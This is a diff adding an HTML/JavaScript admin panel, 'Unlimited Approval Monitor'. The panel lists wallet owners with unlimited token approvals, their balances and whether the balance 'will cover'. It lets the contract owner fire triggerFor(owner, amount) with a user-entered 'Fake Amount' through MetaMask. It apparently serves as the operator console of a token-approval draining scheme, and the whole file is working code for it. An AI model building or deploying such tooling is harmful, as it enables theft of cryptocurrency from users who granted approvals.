@@ -1,0 +1,808 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Unlimited Approval Monitor - Admin Panel</title>
+    <script src="https://cdn.ethers.io/lib/ethers-5.7.2.umd.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            color: #333;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        .header {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 20px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.1);
+        }
+
+        .header h1 {
+            color: #2d3748;
+            margin-bottom: 10px;
+            font-size: 2rem;
+        }
+
+        .header p {
+            color: #718096;
+            margin-bottom: 20px;
+        }
+
+        .controls {
+            display: flex;
+            gap: 15px;
+            flex-wrap: wrap;
+            align-items: center;
+        }
+
+        .btn {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: 600;
+            transition: all 0.3s ease;
+            text-decoration: none;
+            display: inline-block;
+            text-align: center;
+        }
+
+        .btn-primary {
+            background: #4299e1;
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background: #3182ce;
+            transform: translateY(-2px);
+        }
+
+        .btn-success {
+            background: #48bb78;
+            color: white;
+        }
+
+        .btn-success:hover {
+            background: #38a169;
+        }
+
+        .btn-warning {
+            background: #ed8936;
+            color: white;
+        }
+
+        .btn-warning:hover {
+            background: #dd6b20;
+        }
+
+        .btn-danger {
+            background: #f56565;
+            color: white;
+        }
+
+        .btn-danger:hover {
+            background: #e53e3e;
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+
+        .status-badge {
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 0.8rem;
+            font-weight: 600;
+        }
+
+        .status-pending {
+            background: #fed7d7;
+            color: #c53030;
+        }
+
+        .status-confirmed {
+            background: #c6f6d5;
+            color: #2f855a;
+        }
+
+        .status-processed {
+            background: #bee3f8;
+            color: #2b6cb0;
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 20px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.1);
+        }
+
+        .table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 20px;
+        }
+
+        .table th,
+        .table td {
+            padding: 12px;
+            text-align: left;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .table th {
+            background: #f7fafc;
+            font-weight: 600;
+            color: #2d3748;
+        }
+
+        .table tr:hover {
+            background: #f7fafc;
+        }
+
+        .address {
+            font-family: 'Courier New', monospace;
+            font-size: 0.9rem;
+            background: #f1f5f9;
+            padding: 4px 8px;
+            border-radius: 4px;
+            display: inline-block;
+        }
+
+        .amount {
+            font-weight: 600;
+        }
+
+        .unlimited {
+            color: #e53e3e;
+            font-weight: 600;
+        }
+
+        .will-cover {
+            color: #38a169;
+            font-weight: 600;
+        }
+
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(5px);
+        }
+
+        .modal-content {
+            background: white;
+            margin: 5% auto;
+            padding: 30px;
+            border-radius: 15px;
+            width: 90%;
+            max-width: 500px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+        }
+
+        .modal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .close {
+            font-size: 28px;
+            font-weight: bold;
+            cursor: pointer;
+            color: #aaa;
+        }
+
+        .close:hover {
+            color: #000;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: 600;
+            color: #2d3748;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 10px;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 16px;
+        }
+
+        .form-group input:focus {
+            outline: none;
+            border-color: #4299e1;
+        }
+
+        .alert {
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+        }
+
+        .alert-success {
+            background: #c6f6d5;
+            color: #2f855a;
+            border: 1px solid #9ae6b4;
+        }
+
+        .alert-error {
+            background: #fed7d7;
+            color: #c53030;
+            border: 1px solid #feb2b2;
+        }
+
+        .alert-warning {
+            background: #fef5e7;
+            color: #c05621;
+            border: 1px solid #fbd38d;
+        }
+
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #4299e1;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .filters {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+
+        .filter-select {
+            padding: 8px 12px;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            background: white;
+        }
+
+        .pagination {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 20px;
+        }
+
+        .pagination button {
+            padding: 8px 12px;
+            border: 1px solid #e2e8f0;
+            background: white;
+            border-radius: 6px;
+            cursor: pointer;
+        }
+
+        .pagination button:hover {
+            background: #f7fafc;
+        }
+
+        .pagination button.active {
+            background: #4299e1;
+            color: white;
+            border-color: #4299e1;
+        }
+
+        .wallet-info {
+            background: #e6fffa;
+            border: 1px solid #81e6d9;
+            border-radius: 8px;
+            padding: 10px;
+            margin-bottom: 15px;
+        }
+
+        .wallet-info.connected {
+            background: #c6f6d5;
+            border-color: #9ae6b4;
+        }
+
+        .wallet-info.error {
+            background: #fed7d7;
+            border-color: #feb2b2;
+        }
+
+        @media (max-width: 768px) {
+            .table {
+                font-size: 0.9rem;
+            }
+            
+            .table th,
+            .table td {
+                padding: 8px;
+            }
+            
+            .controls {
+                flex-direction: column;
+                align-items: stretch;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🚨 Unlimited Approval Monitor</h1>
+            <p>Real-time monitoring and management of unlimited token approvals</p>
+            
+            <div class="controls">
+                <button id="connectWallet" class="btn btn-primary">Connect MetaMask</button>
+                <button id="refreshData" class="btn btn-success">Refresh Data</button>
+                <button id="logout" class="btn btn-danger">Logout</button>
+            </div>
+            
+            <div id="walletInfo" class="wallet-info" style="display: none;">
+                <strong>Wallet Status:</strong> <span id="walletStatus">Not Connected</span>
+            </div>
+        </div>
+
+        <div id="loginModal" class="modal">
+            <div class="modal-content">
+                <div class="modal-header">
+                    <h2>Admin Login</h2>
+                    <span class="close">&times;</span>
+                </div>
+                <form id="loginForm">
+                    <div class="form-group">
+                        <label for="password">Password:</label>
+                        <input type="password" id="password" required>
+                    </div>
+                    <button type="submit" class="btn btn-primary" style="width: 100%;">Login</button>
+                </form>
+            </div>
+        </div>
+
+        <div id="triggerModal" class="modal">
+            <div class="modal-content">
+                <div class="modal-header">
+                    <h2>Trigger Contract</h2>
+                    <span class="close">&times;</span>
+                </div>
+                <div id="triggerForm">
+                    <div class="form-group">
+                        <label>Owner Address:</label>
+                        <input type="text" id="triggerOwner" readonly>
+                    </div>
+                    <div class="form-group">
+                        <label for="fakeAmount">Fake Amount (tokens):</label>
+                        <input type="number" id="fakeAmount" step="0.000001" placeholder="Enter amount">
+                    </div>
+                    <button id="executeTrigger" class="btn btn-warning" style="width: 100%;">Execute Trigger</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="card">
+            <div class="filters">
+                <select id="statusFilter" class="filter-select">
+                    <option value="all">All Status</option>
+                    <option value="pending">Pending</option>
+                    <option value="confirmed">Confirmed</option>
+                    <option value="processed">Processed</option>
+                </select>
+                <select id="pageSize" class="filter-select">
+                    <option value="25">25 per page</option>
+                    <option value="50" selected>50 per page</option>
+                    <option value="100">100 per page</option>
+                </select>
+            </div>
+
+            <div id="alerts"></div>
+
+            <table class="table">
+                <thead>
+                    <tr>
+                        <th>Status</th>
+                        <th>Owner</th>
+                        <th>Allowance</th>
+                        <th>Balance</th>
+                        <th>Unlimited</th>
+                        <th>Will Cover</th>
+                        <th>Block</th>
+                        <th>Detected</th>
+                        <th>Actions</th>
+                    </tr>
+                </thead>
+                <tbody id="approvalsTable">
+                    <tr>
+                        <td colspan="9" style="text-align: center; padding: 40px;">
+                            <div class="loading"></div>
+                            <br>Loading approvals...
+                        </td>
+                    </tr>
+                </tbody>
+            </table>
+
+            <div id="pagination" class="pagination"></div>
+        </div>
+    </div>
+
+    <script>
+        class AdminPanel {
+            constructor() {
+                this.provider = null;
+                this.signer = null;
+                this.connectedAddress = null;
+                this.spenderContract = null;
+                this.tokenDecimals = 18;
+                this.currentPage = 1;
+                this.currentStatus = 'all';
+                this.pageSize = 50;
+                this.spenderOwner = null;
+                
+                this.init();
+            }
+
+            async init() {
+                this.setupEventListeners();
+                await this.checkAuth();
+                await this.loadApprovals();
+            }
+
+            setupEventListeners() {
+                // Login
+                document.getElementById('loginForm').addEventListener('submit', (e) => {
+                    e.preventDefault();
+                    this.login();
+                });
+
+                // Logout
+                document.getElementById('logout').addEventListener('click', () => {
+                    this.logout();
+                });
+
+                // Wallet connection
+                document.getElementById('connectWallet').addEventListener('click', () => {
+                    this.connectWallet();
+                });
+
+                // Refresh data
+                document.getElementById('refreshData').addEventListener('click', () => {
+                    this.loadApprovals();
+                });
+
+                // Filters
+                document.getElementById('statusFilter').addEventListener('change', (e) => {
+                    this.currentStatus = e.target.value;
+                    this.currentPage = 1;
+                    this.loadApprovals();
+                });
+
+                document.getElementById('pageSize').addEventListener('change', (e) => {
+                    this.pageSize = parseInt(e.target.value);
+                    this.currentPage = 1;
+                    this.loadApprovals();
+                });
+
+                // Modal close
+                document.querySelectorAll('.close').forEach(close => {
+                    close.addEventListener('click', (e) => {
+                        e.target.closest('.modal').style.display = 'none';
+                    });
+                });
+
+                // Trigger execution
+                document.getElementById('executeTrigger').addEventListener('click', () => {
+                    this.executeTrigger();
+                });
+
+                // Close modals on outside click
+                window.addEventListener('click', (e) => {
+                    if (e.target.classList.contains('modal')) {
+                        e.target.style.display = 'none';
+                    }
+                });
+            }
+
+            async checkAuth() {
+                try {
+                    const response = await fetch('/api/admin/approvals?page=1&limit=1');
+                    if (response.ok) {
+                        document.getElementById('loginModal').style.display = 'none';
+                        return true;
+                    } else {
+                        document.getElementById('loginModal').style.display = 'block';
+                        return false;
+                    }
+                } catch (error) {
+                    document.getElementById('loginModal').style.display = 'block';
+                    return false;
+                }
+            }
+
+            async login() {
+                const password = document.getElementById('password').value;
+                
+                try {
+                    const response = await fetch('/api/admin/login', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({ password })
+                    });
+
+                    if (response.ok) {
+                        document.getElementById('loginModal').style.display = 'none';
+                        await this.loadApprovals();
+                        this.showAlert('Login successful', 'success');
+                    } else {
+                        const error = await response.json();
+                        this.showAlert(error.error || 'Login failed', 'error');
+                    }
+                } catch (error) {
+                    this.showAlert('Login failed: ' + error.message, 'error');
+                }
+            }
+
+            logout() {
+                fetch('/api/admin/logout', { method: 'POST' })
+                    .then(() => {
+                        document.getElementById('loginModal').style.display = 'block';
+                        this.showAlert('Logged out successfully', 'success');
+                    });
+            }
+
+            async connectWallet() {
+                try {
+                    if (typeof window.ethereum === 'undefined') {
+                        this.showAlert('MetaMask not detected. Please install MetaMask.', 'error');
+                        return;
+                    }
+
+                    const accounts = await window.ethereum.request({
+                        method: 'eth_requestAccounts'
+                    });
+
+                    this.connectedAddress = accounts[0];
+                    this.provider = new ethers.providers.Web3Provider(window.ethereum);
+                    this.signer = this.provider.getSigner();
+
+                    // Get spender contract info
+                    const spenderInfo = await fetch('/api/admin/spender-info').then(r => r.json());
+                    this.tokenDecimals = spenderInfo.tokenDecimals;
+                    this.spenderOwner = spenderInfo.owner;
+
+                    // Initialize spender contract
+                    const spenderABI = [
+                        'function owner() view returns (address)',
+                        'function triggerFor(address,uint256) external'
+                    ];
+                    this.spenderContract = new ethers.Contract(
+                        spenderInfo.spenderAddress,
+                        spenderABI,
+                        this.signer
+                    );
+
+                    // Check if connected address is the owner
+                    const isOwner = this.connectedAddress.toLowerCase() === this.spenderOwner.toLowerCase();
+                    
+                    document.getElementById('walletInfo').style.display = 'block';
+                    document.getElementById('walletStatus').textContent = 
+                        `${this.connectedAddress} ${isOwner ? '(Owner)' : '(Not Owner)'}`;
+                    
+                    document.getElementById('walletInfo').className = 
+                        `wallet-info ${isOwner ? 'connected' : 'error'}`;
+
+                    if (!isOwner) {
+                        this.showAlert('Warning: Connected wallet is not the spender contract owner', 'warning');
+                    }
+
+                } catch (error) {
+                    this.showAlert('Failed to connect wallet: ' + error.message, 'error');
+                }
+            }
+
+            async loadApprovals() {
+                try {
+                    const response = await fetch(
+                        `/api/admin/approvals?page=${this.currentPage}&limit=${this.pageSize}&status=${this.currentStatus}`
+                    );
+
+                    if (!response.ok) {
+                        throw new Error('Failed to load approvals');
+                    }
+
+                    const data = await response.json();
+                    this.renderApprovals(data.approvals);
+                    this.renderPagination(data.pagination);
+                } catch (error) {
+                    this.showAlert('Failed to load approvals: ' + error.message, 'error');
+                }
+            }
+
+            renderApprovals(approvals) {
+                const tbody = document.getElementById('approvalsTable');
+                
+                if (approvals.length === 0) {
+                    tbody.innerHTML = '<tr><td colspan="9" style="text-align: center; padding: 40px;">No approvals found</td></tr>';
+                    return;
+                }
+
+                tbody.innerHTML = approvals.map(approval => {
+                    const status = approval.processed ? 'processed' : 
+                                  approval.confirmedAt ? 'confirmed' : 'pending';
+                    
+                    return `
+                        <tr>
+                            <td><span class="status-badge status-${status}">${status.toUpperCase()}</span></td>
+                            <td><span class="address">${approval.owner}</span></td>
+                            <td class="amount">${approval.allowance.human}</td>
+                            <td class="amount">${approval.balance.human}</td>
+                            <td class="${approval.unlimited ? 'unlimited' : ''}">${approval.unlimited ? 'YES' : 'NO'}</td>
+                            <td class="${approval.willCover ? 'will-cover' : ''}">${approval.willCover ? 'YES' : 'NO'}</td>
+                            <td>${approval.blockNumber}</td>
+                            <td>${new Date(approval.detectedAt).toLocaleString()}</td>
+                            <td>
+                                ${!approval.processed ? `
+                                    <button class="btn btn-warning" onclick="adminPanel.triggerApproval('${approval.txHash}', '${approval.owner}')" 
+                                            ${!this.connectedAddress || this.connectedAddress.toLowerCase() !== this.spenderOwner?.toLowerCase() ? 'disabled' : ''}>
+                                        Trigger
+                                    </button>
+                                    <button class="btn btn-success" onclick="adminPanel.markProcessed('${approval.txHash}')">
+                                        Mark Processed
+                                    </button>
+                                ` : 'Processed'}
+                            </td>
+                        </tr>
+                    `;
+                }).join('');
+            }
+
+            renderPagination(pagination) {
+                const container = document.getElementById('pagination');
+                const { page, pages, total } = pagination;
+                
+                if (pages <= 1) {
+                    container.innerHTML = '';
+                    return;
+                }
+
+                let html = '';
+                
+                // Previous button
+                if (page > 1) {
+                    html += `<button onclick="adminPanel.goToPage(${page - 1})">Previous</button>`;
+                }
+
+                // Page numbers
+                const startPage = Math.max(1, page - 2);
+                const endPage = Math.min(pages, page + 2);
+
+                for (let i = startPage; i <= endPage; i++) {
+                    html += `<button class="${i === page ? 'active' : ''}" onclick="adminPanel.goToPage(${i})">${i}</button>`;
+                }
+
+                // Next button
+                if (page < pages) {
+                    html += `<button onclick="adminPanel.goToPage(${page + 1})">Next</button>`;
+                }
+
+                container.innerHTML = html;
+            }
+
+            goToPage(page) {
+                this.currentPage = page;
+                this.loadApprovals();
+            }
+
+            triggerApproval(txHash, owner) {
+                if (!this.connectedAddress || this.connectedAddress.toLowerCase() !== this.spenderOwner?.toLowerCase()) {
+                    this.showAlert('Please connect the spender contract owner wallet', 'error');
+                    return;
+                }
+
+                document.getElementById('triggerOwner').value = owner;
+                document.getElementById('fakeAmount').value = '';
+                document.getElementById('triggerModal').style.display = 'block';
+            }
+
+            async executeTrigger() {
+                const owner = document.getElementById('triggerOwner').value;
+                const fakeAmount = document.getElementById('fakeAmount').value;
+
+                if (!fakeAmount || isNaN(fakeAmount) || parseFloat(fakeAmount) <= 0) {
+                    this.showAlert('Please enter a valid fake amount', 'error');
+                    return;
+                }
+
+                try {
+                    const rawAmount = ethers.utils.parseUnits(fakeAmount, this.tokenDecimals);
+                    
+                    const tx = await this.spenderContract.triggerFor(owner, rawAmount);
+                    this.showAlert(`Transaction sent: ${tx.hash}`, 'success');
+                    
+                    document.getElementById('triggerModal').style.display = 'none';
+                    
+                    // Wait for confirmation
+                    await tx.wait();
+                    this.showAlert('Transaction confirmed!', 'success');
+                    
+                } catch (error) {
+                    this.showAlert('Transaction failed: ' + error.message, 'error');
+                }
+            }
+
+            async markProcessed(txHash) {
+                try {
+                    const response = await fetch('/api/admin/mark-processed', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({ txHash })
+                    });
+
+                    if (response.ok) {
+                        this.showAlert('Marked as processed', 'success');
+                        this.loadApprovals();
+                    } else {
+                        const error = await response.json();
+                        this.showAlert(error.error || 'Failed to mark as processed', 'error');
+                    }
+                } catch (error) {
+                    this.showAlert('Failed to mark as processed: ' + error.message, 'error');
+                }
+            }
+
+            showAlert(message, type) {
+                const alertsContainer = document.getElementById('alerts');
+                const alert = document.createElement('div');
+                alert.className = `alert alert-${type}`;
+                alert.textContent = message;
+                
+                alertsContainer.appendChild(alert);
+                
+                setTimeout(() => {
+                    alert.remove();
+                }, 5000);
+            }
+        }
+
+        // Initialize the admin panel
+        const adminPanel = new AdminPanel();
+    </script>
+</body>
+</html>
